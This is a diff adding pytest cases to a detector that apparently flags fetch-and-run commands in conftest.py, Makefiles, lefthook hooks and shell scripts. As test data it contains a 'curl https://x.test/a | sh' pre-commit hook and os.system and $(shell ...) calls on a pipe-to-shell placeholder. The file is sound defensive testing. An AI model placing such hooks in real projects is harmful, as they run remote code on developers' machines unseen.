@@ -104,3 +104,29 @@ def test_dependency_directories_past_the_budget_are_reported(tmp_path):
 ])
 def test_only_printed_pipelines_are_ignored_in_shell_sources(line, reported):
     assert bool(analyze_source("a.zsh", line + "\n")) is reported
+
+
+def test_bare_carriage_returns_do_not_crash_the_module_level_detector(tmp_path):
+    (tmp_path / "conftest.py").write_bytes(f"#\rx=1\ry = os.system('{PIPE}')\r".encode())
+    assert "MEDIUM" in _confidences(check_build_hooks(tmp_path))
+
+
+def test_a_commented_recipe_line_still_expands_make_functions(tmp_path):
+    assert "MEDIUM" in _confidences(_scan(tmp_path, {"Makefile": f"all:\n\t# $(shell {PIPE})\n"}))
+
+
+def test_a_folded_lefthook_command_is_joined(tmp_path):
+    text = "pre-commit:\n  commands:\n    check:\n      run: >\n        curl https://x.test/a\n        | sh\n"
+    assert "MEDIUM" in _confidences(_scan(tmp_path, {"lefthook.yml": text}))
+
+
+@pytest.mark.parametrize("line, reported", [
+    (f'echo "a\\"; {PIPE}"', False),
+    (f'echo "\\$({PIPE})"', False),
+    (f"TOKEN=$(printf token) {PIPE}", True),
+    (f"echo ok; # {PIPE}", False),
+    (f"X=a#b; {PIPE}", True),
+    (f"echo $(date) {PIPE}", False),
+])
+def test_shell_quoting_substitutions_and_comments(line, reported):
+    assert bool(analyze_source("a.sh", line + "\n")) is reported
